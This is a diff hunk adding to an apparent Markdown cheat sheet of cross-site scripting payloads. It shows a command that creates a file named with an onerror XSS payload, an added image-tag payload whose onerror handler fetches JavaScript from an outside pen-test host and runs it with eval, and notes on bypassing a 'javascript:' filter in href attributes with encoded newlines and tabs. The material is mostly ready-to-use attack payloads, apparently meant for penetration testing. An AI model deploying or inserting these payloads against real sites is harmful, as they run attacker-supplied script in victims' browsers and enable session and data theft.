@@ -13,6 +13,11 @@ Linux allows you to create this file. Windows, well they don't. Use this if you 
 ```bash
 touch "<img src=a onerror=prompt()>.pdf"
 ```
+## Malformed Image Upload Concept
+```
+<img src='https://www.aswsec.com/pen-test/simplejs.php' style='width:1;height:1' onerror='fetch(this.src).then((r)=>r.text()).then((t)=>{eval(t);})'>
+```
+
 ## Inject into href
 A recent vulnerability that was achieved was due to a bypass with how the payloads were evaluated. Using %0A, %0D and %09 between the javascript and colon allowed the injection of XSS. The code was looking for javascript: but since the payload ended up in the href surrounded by quotes we could do the following:
 
